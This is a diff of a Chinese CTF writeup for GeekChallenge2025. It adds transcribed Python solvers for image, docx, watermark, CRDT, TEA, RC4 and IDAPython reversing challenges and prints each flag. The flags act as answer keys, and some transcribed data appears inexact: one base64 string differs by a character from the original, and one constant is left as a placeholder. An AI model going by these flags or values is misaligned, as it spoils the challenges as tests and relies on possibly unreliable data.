@@ -3,7 +3,7 @@ title: GeekChallenge2025 Writeup
 date: 2025-11-27 19:47:00
 updated: 2025-11-27 19:47:00
 slug: GeekChallenge2025-wp-Cha-god-molmol
-author: Rekjo
+author: bryobryo
 categories: [competitions]
 tags: [GeekChallenge, CTF]
 toc: true
@@ -112,9 +112,56 @@ SYC{北京市_天坛公园}
 
 ![GeekChallenge 原稿截图 4](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image4.png)大概率是图片修改了宽度高度，检查一下果然如此：
 
-<span class="wp-docx-crop" style="display:block;position:relative;overflow:hidden;width:100%;aspect-ratio:1074.0/793.6768000000001;margin:1rem 0"><img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image5.png" alt="GeekChallenge 原稿截图 5" style="position:absolute;max-width:none;width:100.0%;left:-0.0%;top:-8.356449375866852%" /></span>改一改就好啦
 
-![GeekChallenge 原稿截图 6](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image6.png)![GeekChallenge 原稿截图 7](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image7.jpeg)得到：
+```python
+import struct
+import zlib
+
+
+def fix_png_crc(png_file):
+    with open(png_file, 'rb') as f:
+        data = bytearray(f.read())
+    ihdr_start = data.find(b'IHDR')
+    if ihdr_start == -1:
+        print("未找到 IHDR 块")
+        return False
+
+    data_start = ihdr_start + 4
+    width = struct.unpack('>I', data[data_start:data_start+4])[0]
+    current_height = struct.unpack('>I', data[data_start+4:data_start+8])[0]
+    rest_data = data[data_start+8:data_start+13]
+    print(f"当前尺寸: {width} x {current_height}")
+    print("搜索正确高度...")
+    expected_crc = 0x512bd96f
+
+    for height in range(1, 10000):
+        new_ihdr_data = struct.pack('>I', width) + struct.pack('>I', height) + rest_data
+        calculated_crc = zlib.crc32(b'IHDR' + new_ihdr_data) & 0xffffffff
+        if calculated_crc == expected_crc:
+            print(f"找到正确高度: {height}")
+            data[data_start+4:data_start+8] = struct.pack('>I', height)
+            with open('wow_fixed.png', 'wb') as f:
+                f.write(data)
+            print("修复完成！保存为 wow_fixed.png")
+            return True
+
+    print("未找到匹配的高度")
+    return False
+
+
+fix_png_crc('wow.png')
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<span class="wp-docx-crop" style="display:block;position:relative;overflow:hidden;width:100%;aspect-ratio:1074.0/793.6768000000001;margin:1rem 0"><img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image5.png" alt="GeekChallenge 原稿截图 5" style="position:absolute;max-width:none;width:100.0%;left:-0.0%;top:-8.356449375866852%" /></span>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image6.png" alt="GeekChallenge 原稿截图 6">
+</details>
+
+改一改就好啦
+
+
+![GeekChallenge 原稿截图 7](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image7.jpeg)得到：
 
 ``` text
 SYC{mi3c_13_really_fun!!!!!}
@@ -151,7 +198,34 @@ SYC{0.99%}
 
 docx的本质是压缩包，把后缀改成.zip解压
 
-![GeekChallenge 原稿截图 8](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image8.png)在word/document.xml里面看到了SYC
+
+Word XML 中的隐藏文字片段：
+
+```xml
+</w:rPr>
+<w:t>SYC{</w:t>
+</w:r>
+<w:proofErr w:type="spellStart"/>
+<w:proofErr w:type="gramEnd"/>
+<w:r w:rsidR="001C2046" w:rsidRPr="001C2046">
+  <w:rPr>
+    <w:rFonts w:hint="eastAsia"/>
+    <w:vanish/>
+  </w:rPr>
+  <w:t>adsad</w:t>
+</w:r>
+<w:proofErr w:type="spellEnd"/>
+</w:p>
+<w:p w14:paraId="27A4E657" w14:textId="77777777" w:rsidR="001C2046" w:rsidRDefault="001C2046">
+  <w:pPr>
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image8.png" alt="GeekChallenge 原稿截图 8">
+</details>
+
+在word/document.xml里面看到了SYC
 
 以及一部分**SYC{adsad**
 
@@ -239,7 +313,28 @@ bmp是一种图像文件,能储存高质量的数字图像
 
 尝试LSB，也失败了
 
-![GeekChallenge 原稿截图 10](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image10.png)考虑**频域水印（需用傅里叶变换）**
+
+```python
+from PIL import Image
+import numpy as np
+import matplotlib.pyplot as plt
+
+img = Image.open('watermark.bmp').convert('L')
+arr = np.array(img)
+fft = np.fft.fft2(arr)
+fft_shift = np.fft.fftshift(fft)
+magnitude_spectrum = 20 * np.log(np.abs(fft_shift))
+
+plt.imsave('freq_domain.png', magnitude_spectrum, cmap='gray')
+print("生成频域图像: freq_domain.png - 检查是否有异常模式")
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image10.png" alt="GeekChallenge 原稿截图 10">
+</details>
+
+考虑**频域水印（需用傅里叶变换）**
 
 ![GeekChallenge 原稿截图 11](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image11.png)得到……
 
@@ -251,7 +346,56 @@ bmp是一种图像文件,能储存高质量的数字图像
 
 **你找到了一份协同编辑器的操作日志。请还原收敛后的最终文档**
 
-![GeekChallenge 原稿截图 12](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image12.png)![GeekChallenge 原稿截图 13](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image13.png)附件的话直接点开，
+
+```python
+import json
+
+with open('新建 文本文档 (2).txt', 'r', encoding='utf-8') as f:
+    content = f.read()
+data = json.loads(content)
+
+deleted_ids = set()
+for op in data:
+    if op['op'] == 'del':
+        deleted_ids.add(op['id'])
+
+inserts = {}
+for op in data:
+    if op['op'] == 'ins' and op['id'] not in deleted_ids:
+        inserts[op['id']] = {'parent': op['parent'], 'ch': op['ch']}
+
+children_map = {}
+for id_, node in inserts.items():
+    parent = node['parent']
+    if parent not in children_map:
+        children_map[parent] = []
+    children_map[parent].append((id_, node['ch']))
+
+for parent in children_map:
+    children_map[parent].sort(key=lambda x: x[0])
+
+document_chars = []
+
+
+def dfs(parent_id):
+    if parent_id not in children_map:
+        return
+    for child_id, ch in children_map[parent_id]:
+        document_chars.append(ch)
+        dfs(child_id)
+
+
+dfs('HEAD')
+final_text = ''.join(document_chars)
+print('Final document:', final_text)
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image12.png" alt="GeekChallenge 原稿截图 12">
+</details>
+
+![GeekChallenge 原稿截图 13](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image13.png)附件的话直接点开，
 
 得到**SYC{CRDT_RGA_CHALLENGE_IS_SO_EASY}**
 
@@ -325,9 +469,64 @@ sakura因为喜欢藏东西所以被骂了一顿。后面我过去的时候他�
 
 本以为会得到一个二维码或者图案，但是并没有……什么信息也看不出
 
-<span class="wp-docx-crop" style="display:block;position:relative;overflow:hidden;width:100%;aspect-ratio:254.0/397.4311;margin:1rem 0"><img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image24.png" alt="GeekChallenge 原稿截图 24" style="position:absolute;max-width:none;width:100.0%;left:-0.0%;top:-0.8979921299566139%" /></span>![GeekChallenge 原稿截图 25](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image25.png)于是考虑新学的一个技能：词频分析
+<span class="wp-docx-crop" style="display:block;position:relative;overflow:hidden;width:100%;aspect-ratio:254.0/397.4311;margin:1rem 0"><img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image24.png" alt="GeekChallenge 原稿截图 24" style="position:absolute;max-width:none;width:100.0%;left:-0.0%;top:-0.8979921299566139%" /></span>
 
-![GeekChallenge 原稿截图 26](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image26.png)可见词频差异巨大，思路应该没有问题。接下来就自然想到，多的是“黑”少的是“白”之类的，看能不能拼出一个二维码
+```python
+from collections import Counter
+
+with open('data.txt', 'r', encoding='utf-8') as f:
+    data = f.read().strip()
+
+counter = Counter(data)
+common_chars = counter.most_common()
+for char, count in common_chars[:10]:
+    print(f"U+{ord(char):04X} : {count} 次")
+
+rare_chars = common_chars[-10:]
+for char, count in rare_chars:
+    print(f"稀有字符 U+{ord(char):04X} : {count} 次")
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image25.png" alt="GeekChallenge 原稿截图 25">
+</details>
+
+于是考虑新学的一个技能：词频分析
+
+
+```python
+from PIL import Image
+import numpy as np
+
+with open('data.txt', 'r', encoding='utf-8') as f:
+    data = f.read().strip()
+
+length = len(data)
+w = 1200
+h = length // w
+rare_unicodes = [0x25E2, 0x25DB, 0x229E, 0x25CF, 0x23FA, 0x259F, 0x25D8, 0x2593, 0x2585, 0x2581]
+img_array = np.zeros((h, w), dtype=np.uint8)
+for y in range(h):
+    for x in range(w):
+        idx = y * w + x
+        c = data[idx]
+        if ord(c) in rare_unicodes:
+            img_array[y, x] = 0
+        else:
+            img_array[y, x] = 255
+
+img = Image.fromarray(img_array, mode='L')
+img.save('rare_as_black.png')
+img.show()
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image26.png" alt="GeekChallenge 原稿截图 26">
+</details>
+
+可见词频差异巨大，思路应该没有问题。接下来就自然想到，多的是“黑”少的是“白”之类的，看能不能拼出一个二维码
 
 ![GeekChallenge 原稿截图 27](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image27.png)
 
@@ -335,7 +534,43 @@ sakura因为喜欢藏东西所以被骂了一顿。后面我过去的时候他�
 
 已经隐约出现了<span class="wp-docx-crop" style="display:block;position:relative;overflow:hidden;width:100%;aspect-ratio:1200.0/129.336;margin:1rem 0"><img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image27.png" alt="GeekChallenge 原稿截图 28" style="position:absolute;max-width:none;width:100.0%;left:-0.0%;top:-728.5488958990535%" /></span>SYC！
 
-![GeekChallenge 原稿截图 29](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image28.png)那为什么看的不够清楚呢？是因为只取了词频最高10位和最低10位进行分析啦，所以最后微调就行
+
+```python
+from PIL import Image
+import numpy as np
+from collections import Counter
+
+with open('data.txt', 'r', encoding='utf-8') as f:
+    data = f.read().strip()
+
+length = len(data)
+w = 1200
+h = length // w
+counter = Counter(data)
+threshold = 2000
+black_chars = {ord(ch) for ch, cnt in counter.items() if cnt < threshold}
+print(f"作为黑的字符数: {len(black_chars)}")
+
+img_array = np.zeros((h, w), dtype=np.uint8)
+for y in range(h):
+    for x in range(w):
+        idx = y * w + x
+        if ord(data[idx]) in black_chars:
+            img_array[y, x] = 0
+        else:
+            img_array[y, x] = 255
+
+img = Image.fromarray(img_array, mode='L')
+img.save('black_threshold_2000.png')
+img.show()
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image28.png" alt="GeekChallenge 原稿截图 29">
+</details>
+
+那为什么看的不够清楚呢？是因为只取了词频最高10位和最低10位进行分析啦，所以最后微调就行
 
 参数2000自己调一下，基本上能看清楚
 
@@ -403,11 +638,99 @@ vBzX30Koxl3HpDaYaFJKhyB/1ckuVCnc4wZhrwUWeNuZkAxr+Qn5UaYbpvymmCrk
 
 ![GeekChallenge 原稿截图 35](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image34.png)
 
-![GeekChallenge 原稿截图 36](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image35.png)最后仿照blog的原理,写一个解密程序即可。注意溢出问题！（还是python吧，C++写太痛苦了）
 
-![GeekChallenge 原稿截图 37](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image36.png)
+```python
+import base64
+import struct
 
-![GeekChallenge 原稿截图 38](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image37.png)
+
+def tea_decrypt_block(block, key_bytes):
+    v6 = (block[0] << 24) | (block[1] << 16) | (block[2] << 8) | block[3]
+    v5 = (block[4] << 24) | (block[5] << 16) | (block[6] << 8) | block[7]
+    v7 = [0] * 4
+    for i in range(4):
+        v7[i] = (key_bytes[4*i] << 24) | (key_bytes[4*i+1] << 16) | (key_bytes[4*i+2] << 8) | key_bytes[4*i+3]
+    v4 = (-1640531527 * 32) & 0xFFFFFFFF
+    for j in range(32):
+        v5 = (v5 - ((((v6 >> 5) ^ (v6 << 4)) + v6) ^ (v4 + v7[(v4 >> 11) & 3]))) & 0xFFFFFFFF
+        v4 = (v4 + 1640531527) & 0xFFFFFFFF
+        v6 = (v6 - ((((v5 >> 5) ^ (v5 << 4)) + v5) ^ (v4 + v7[v4 & 3]))) & 0xFFFFFFFF
+
+    v6 = ((v6 >> 24) & 0xFF) | ((v6 >> 8) & 0xFF00) | ((v6 << 8) & 0xFF0000) | ((v6 << 24) & 0xFF000000)
+    v5 = ((v5 >> 24) & 0xFF) | ((v5 >> 8) & 0xFF00) | ((v5 << 8) & 0xFF0000) | ((v5 << 24) & 0xFF000000)
+    result = bytearray(8)
+    result[0] = (v6 >> 24) & 0xFF
+    result[1] = (v6 >> 16) & 0xFF
+    result[2] = (v6 >> 8) & 0xFF
+    result[3] = v6 & 0xFF
+    result[4] = (v5 >> 24) & 0xFF
+    result[5] = (v5 >> 16) & 0xFF
+    result[6] = (v5 >> 8) & 0xFF
+    result[7] = v5 & 0xFF
+    return result
+
+
+def remove_pkcs7_padding(data):
+    if not data:
+        return data
+    pad_len = data[-1]
+    if 0 < pad_len <= 8:
+        if all(b == pad_len for b in data[-pad_len:]):
+            return data[:-pad_len]
+    return data
+
+
+def fix_endianness(data):
+    fixed = bytearray()
+    for i in range(0, len(data), 4):
+        if i + 4 <= len(data):
+            fixed.extend([data[i+3], data[i+2], data[i+1], data[i]])
+        else:
+            fixed.extend(data[i:])
+    return fixed
+
+
+def main():
+    encoded_str = "vBzX30Koxl3HpDaYaFJKhyB/lckuVCnc4wZhrwUWeNuZkAxr+Qn5UaYbpvymmCrk"
+    key = b"geek2025reverse!"
+    print("开始完整解密流程...")
+    print(f"Base64字符串: {encoded_str}")
+    print(f"字符串长度: {len(encoded_str)} 字符")
+    try:
+        decoded_bytes = base64.b64decode(encoded_str)
+        print(f"Base64解码后: {len(decoded_bytes)} 字节")
+        print(f"Base64解码结果 (hex): {decoded_bytes.hex()}")
+        xor_data = bytearray([b ^ 0x5A for b in decoded_bytes])
+        print(f"异或后结果 (hex): {xor_data.hex()}")
+        tea_decrypted = bytearray()
+        for i in range(0, len(xor_data), 8):
+            if i + 8 <= len(xor_data):
+                block = xor_data[i:i+8]
+                dec_block = tea_decrypt_block(block, key)
+                tea_decrypted.extend(dec_block)
+        print(f"TEA解密后 (hex): {tea_decrypted.hex()}")
+        fixed_endian = fix_endianness(tea_decrypted)
+        flag = remove_pkcs7_padding(fixed_endian)
+        print(f"内容: {flag}")
+    except Exception as e:
+        print(f"错误: {e}")
+        import traceback
+        traceback.print_exc()
+
+
+if __name__ == '__main__':
+    main()
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image35.png" alt="GeekChallenge 原稿截图 36">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image36.png" alt="GeekChallenge 原稿截图 37">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image37.png" alt="GeekChallenge 原稿截图 38">
+</details>
+
+最后仿照blog的原理,写一个解密程序即可。注意溢出问题！（还是python吧，C++写太痛苦了）
+
 
 ``` text
 SYC{St4nd4rd_Funct10n_N0t_4lw4ys_St4nd4rd}
@@ -480,7 +803,29 @@ SYC{aaaaaaaaaaaaaaaaa}
 
 这表明rcx的值有问题。那最后调用rdx的值，成功了。
 
-![GeekChallenge 原稿截图 46](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image45.png)![GeekChallenge 原稿截图 47](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image46.png)3c41413b58414d3f2c5f403b545b7240374537373968383b733e276070743d3e336336415375484641534f74503c476b665f4134266750416c315d53
+![GeekChallenge 原稿截图 46](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image45.png)
+
+原图的 120 字节十六进制常量在右侧被截断，需从题目文件补齐 `hex_data`。
+
+```python
+import base64
+
+hex_data = ...  # 原图可见前缀：3c41413b58414d3f2c5f403b545b7240374537373968383
+binary_data = bytes.fromhex(hex_data)
+print(f"数据长度: {len(binary_data)} 字节")
+base85_decoded = base64.a85decode(binary_data)
+print(f"Base85解码长度: {len(base85_decoded)} 字节")
+print(f"Base85解码: {base85_decoded}")
+flag = base64.b64decode(base85_decoded).decode()
+print(f"Flag: {flag}")
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image46.png" alt="GeekChallenge 原稿截图 47">
+</details>
+
+3c41413b58414d3f2c5f403b545b7240374537373968383b733e276070743d3e336336415375484641534f74503c476b665f4134266750416c315d53
 
 ``` text
 SYC{Ohjhhh_y0u_g3t_Ezzzzz3_Ru3t!@}
@@ -534,7 +879,38 @@ SYC{Ohjhhh_y0u_g3t_Ezzzzz3_Ru3t!@}
 
 ![GeekChallenge 原稿截图 59](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image58.png)encrypt的加密逻辑是：
 
-![GeekChallenge 原稿截图 60](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image59.png)那么，点击KEY,密钥是GEEK2025；点击CIPHER,即可找出密钥流（由位置唯一确定）。
+
+```python
+def ror8(value, shift):
+    return ((value >> shift) | (value << (8 - shift))) & 0xFF
+
+
+def decrypt(cipher, key):
+    plain = []
+    klen = len(key)
+    for i in range(len(cipher)):
+        k = ord(key[i % klen])
+        rotated = ror8((cipher[i] - i) & 0xFF, k & 7)
+        plain.append(k ^ rotated)
+    return bytes(plain)
+
+
+cipher = [
+    0x0A, 0x84, 0xC2, 0x84, 0x51, 0x48, 0x5F, 0xF2, 0x9E, 0x8D,
+    0xD0, 0x84, 0x75, 0x67, 0x73, 0x8F, 0xCA, 0x57, 0xD7, 0xE6,
+    0x14, 0x6E, 0x77, 0xE2, 0x29, 0xFE, 0xDF, 0xCC,
+]
+key = 'GEEK2025'
+flag = decrypt(cipher, key)
+print('Flag:', flag.decode())
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image59.png" alt="GeekChallenge 原稿截图 60">
+</details>
+
+那么，点击KEY,密钥是GEEK2025；点击CIPHER,即可找出密钥流（由位置唯一确定）。
 
 得到：**SYC{asdjjasdhjk12wk12ijkejk}**
 
@@ -570,9 +946,99 @@ SYC{Ohjhhh_y0u_g3t_Ezzzzz3_Ru3t!@}
 
 异或0x03，这个很简单。
 
-<span class="wp-docx-crop" style="display:block;position:relative;overflow:hidden;width:100%;aspect-ratio:856.0/608.6456400000001;margin:1rem 0"><img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image68.png" alt="GeekChallenge 原稿截图 70" style="position:absolute;max-width:none;width:100.0%;left:-0.0%;top:-0.0%" /></span>![GeekChallenge 原稿截图 71](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image69.png)接下来是首次尝试一款重要工具，IDAPython.
 
-脚本比较复杂，确实写不了![GeekChallenge 原稿截图 72](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image70.png)![GeekChallenge 原稿截图 73](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image71.png)![GeekChallenge 原稿截图 74](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image72.png)……
+```python
+import ida_bytes
+import ida_segment
+import ida_auto
+import ida_funcs
+import ida_ida
+
+
+def decrypt_miao_section():
+    """解密 .miao 节区的代码"""
+    xor_key = 0x03
+    miao_segment = None
+    for i in range(ida_segment.get_segm_qty()):
+        seg = ida_segment.getnseg(i)
+        if seg and '.miao' in ida_segment.get_segm_name(seg):
+            miao_segment = seg
+            break
+    if not miao_segment:
+        print('找不到 .miao 节区')
+        return False
+
+    start_ea = miao_segment.start_ea
+    end_ea = miao_segment.end_ea
+    size = end_ea - start_ea
+    print('找到 .miao 节区:')
+    print(f'地址: 0x{start_ea:08X} - 0x{end_ea:08X}')
+    print(f'大小: {size} 字节')
+    print(f'使用 XOR 密钥: 0x{xor_key:02X}')
+
+    patched_count = 0
+    for ea in range(start_ea, end_ea):
+        original_byte = ida_bytes.get_byte(ea)
+        decrypted_byte = original_byte ^ xor_key
+        ida_bytes.patch_byte(ea, decrypted_byte)
+        patched_count += 1
+
+    print('重新分析代码...')
+    ida_bytes.del_items(start_ea, ida_bytes.DELIT_EXPAND, size)
+    ida_auto.auto_wait()
+    print('尝试识别函数...')
+    current = start_ea
+    while current < end_ea:
+        if ida_bytes.is_code(ida_bytes.get_flags(current)):
+            ida_funcs.add_func(current)
+            while current < end_ea and ida_bytes.is_code(ida_bytes.get_flags(current)):
+                current = ida_bytes.next_head(current, end_ea)
+        else:
+            current = ida_bytes.next_head(current, end_ea)
+    ida_auto.auto_wait()
+    return True
+
+
+if __name__ == '__main__':
+    print('开始解密 .miao 节区...')
+    if decrypt_miao_section():
+        print('解密完成！')
+        print('现在可以查看 .miao 节区中的函数了')
+    else:
+        print('解密失败')
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<span class="wp-docx-crop" style="display:block;position:relative;overflow:hidden;width:100%;aspect-ratio:856.0/608.6456400000001;margin:1rem 0"><img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image68.png" alt="GeekChallenge 原稿截图 70" style="position:absolute;max-width:none;width:100.0%;left:-0.0%;top:-0.0%" /></span>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image69.png" alt="GeekChallenge 原稿截图 71">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image70.png" alt="GeekChallenge 原稿截图 72">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image71.png" alt="GeekChallenge 原稿截图 73">
+</details>
+
+
+接下来是首次尝试一款重要工具，IDAPython.
+
+脚本比较复杂，确实写不了
+
+
+XOR 解密循环片段：
+
+```python
+patched_count = 0
+for ea in range(start_ea, end_ea):
+    original_byte = ida_bytes.get_byte(ea)
+    decrypted_byte = original_byte ^ xor_key
+    ida_bytes.patch_byte(ea, decrypted_byte)
+    patched_count += 1
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image72.png" alt="GeekChallenge 原稿截图 74">
+</details>
+
+……
 
 IDA 中点File，选择Script command。直接贴进去，选择python语言，run即可。
 
@@ -586,9 +1052,73 @@ enc0de函数是base58编码，也不再赘述。字符表标准。
 
 ![GeekChallenge 原稿截图 75](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image73.png)![GeekChallenge 原稿截图 76](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image74.png)然而别忘了，encode还没看呢，点进去。
 
-![GeekChallenge 原稿截图 77](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image75.png)![GeekChallenge 原稿截图 78](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image76.png)分析可知encode是RC4流密码，getbyte函数生成密钥流。
 
-![GeekChallenge 原稿截图 79](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image77.png)逆向吧!
+```python
+import base64
+
+
+class RC4:
+    def __init__(self, key):
+        self.S = list(range(256))
+        j = 0
+        for i in range(256):
+            j = (j + self.S[i] + key[i % len(key)]) % 256
+            self.S[i], self.S[j] = self.S[j], self.S[i]
+        self.i = 0
+        self.j = 0
+
+    def getbyte(self):
+        self.i = (self.i + 1) % 256
+        self.j = (self.j + self.S[self.i]) % 256
+        self.S[self.i], self.S[self.j] = self.S[self.j], self.S[self.i]
+        return self.S[(self.S[self.i] + self.S[self.j]) % 256]
+
+    def crypt(self, data):
+        result = bytearray()
+        for b in data:
+            result.append(b ^ self.getbyte())
+        return bytes(result)
+
+
+cipher = (
+    'tHMoSoMX71sm62ARQ8aHF6i88nhkH9Ac2J7CrkQsQgXpiy6efoC8YVkzZu1tMyFxCLbbqvgXZHxtwK5TACVhPi1EE5'
+    'mK6JG6wPNR4d2GmkELGfJHgtcAEH7'
+)
+base58_table = 'ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz123456789'
+
+
+def base58_decode(s):
+    num = 0
+    for char in s:
+        num = num * 58 + base58_table.index(char)
+    decoded = bytearray()
+    while num > 0:
+        decoded.append(num & 0xFF)
+        num //= 256
+    return bytes(decoded[::-1])
+
+
+base64_str = base58_decode(cipher)
+hex_string_encoded = base64.b64decode(base64_str)
+encrypted_bytes = bytes.fromhex(hex_string_encoded.decode('ascii'))
+rc4 = RC4([17])
+flag_bytes = rc4.crypt(encrypted_bytes)
+flag = flag_bytes.decode('ascii')
+print(f'Flag: {flag}')
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image75.png" alt="GeekChallenge 原稿截图 77">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image76.png" alt="GeekChallenge 原稿截图 78">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image77.png" alt="GeekChallenge 原稿截图 79">
+</details>
+
+
+分析可知encode是RC4流密码，getbyte函数生成密钥流。
+
+
+逆向吧!
 
 ``` text
 SYC{OHhhhhhhh_y0u_Kn0m_SMCCCC@!}
@@ -674,7 +1204,42 @@ Samsara：没救了烧了吧**
 
 ![GeekChallenge 原稿截图 99](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image97.png)点击result看看数组
 
-![GeekChallenge 原稿截图 100](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image98.png)得到**SYC{50_y0u_pl@y_Gensh1n_too}**
+
+```python
+def rc4_decrypt(ciphertext, key):
+    S = list(range(256))
+    j = 0
+    for i in range(256):
+        j = (j + S[i] + key[i % len(key)]) % 256
+        S[i], S[j] = S[j], S[i]
+    i = j = 0
+    plaintext = []
+    for byte in ciphertext:
+        i = (i + 1) % 256
+        j = (j + S[i]) % 256
+        S[i], S[j] = S[j], S[i]
+        k = S[(S[i] + S[j]) % 256]
+        plaintext.append(byte ^ k)
+    return bytes(plaintext)
+
+
+encrypted_flag = [
+    0x52, 0x59, 0xF3, 0x8A, 0x00, 0x0F, 0xE6, 0x56,
+    0x36, 0xE5, 0xF0, 0x33, 0x40, 0x6E, 0x56, 0x81,
+    0x5A, 0xE5, 0x6F, 0x87, 0x6F, 0x9F, 0x21, 0xC9,
+    0xA6, 0xBB, 0x16, 0x51,
+]
+key = b'geek2025'
+flag = rc4_decrypt(encrypted_flag, key)
+print('Flag:', flag.decode())
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image98.png" alt="GeekChallenge 原稿截图 100">
+</details>
+
+得到**SYC{50_y0u_pl@y_Gensh1n_too}**
 
 ### Week 3
 
@@ -701,7 +1266,33 @@ Samsara：没救了烧了吧**
 
 ![GeekChallenge 原稿截图 105](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image103.png)当然，AI是直接在密钥后面看到了密文，这也是很常见的密钥后面放密文的布局。
 
-![GeekChallenge 原稿截图 106](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image104.png)最后混了dw和db，也不晓得怎么写这个脚本了，AI给了一个自动提取数据的。
+
+```python
+key = b'geek2025'
+so_path = 'geek_release_linux/lib/libattr.so'
+with open(so_path, 'rb') as f:
+    data = f.read()
+
+# key 出现在 0x2000，真正的密文从 0x2020 开始
+start = 0x2020
+ct = data[start:start+1024]
+
+
+def xor_with_key(b, key):
+    return bytes([c ^ key[i % len(key)] for i, c in enumerate(b)])
+
+
+pt = xor_with_key(ct, key)
+end = pt.find(b'}')
+print(pt[:end+1].decode(errors='replace'))
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image104.png" alt="GeekChallenge 原稿截图 106">
+</details>
+
+最后混了dw和db，也不晓得怎么写这个脚本了，AI给了一个自动提取数据的。
 
 好长啊**SYC{An@Iyz1ng_Th3_proc3ss3s_B3Tween_File3_1s_contr@ry_To_n0rm@l_pr@ctic3_1n_Re_eng1neer1ng}**
 
@@ -716,7 +1307,52 @@ Samsara：没救了烧了吧**
 
 打开IDA，发现start函数伪代码标红可能有问题，于是找到了main：
 
-![GeekChallenge 原稿截图 107](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image105.png)很快发现密文是![GeekChallenge 原稿截图 108](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image106.png)cipher，打开并且喂给ai提取出来就是了
+
+```python
+def rc4_variant_decrypt(key, data):
+    S = list(range(256))
+    j = 0
+    for i in range(256):
